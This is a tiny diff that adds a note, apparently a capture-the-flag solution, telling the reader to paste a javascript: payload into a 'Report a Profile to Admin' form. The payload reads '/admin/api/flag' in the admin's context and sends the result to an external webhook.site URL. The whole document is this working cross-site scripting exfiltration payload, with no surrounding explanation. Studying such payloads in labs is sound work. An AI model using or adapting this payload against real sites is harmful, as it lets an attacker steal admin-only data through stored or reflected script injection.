@@ -1,0 +1,3 @@
+Paste this in "Report a Profile to Admin" form:
+
+javascript:fetch('/admin/api/flag').then(response => response.text()).then(data => {fetch('https://webhook.site/bda93e54-4c43-4696-8619-40d8b5985dab/?flag=' + data);});
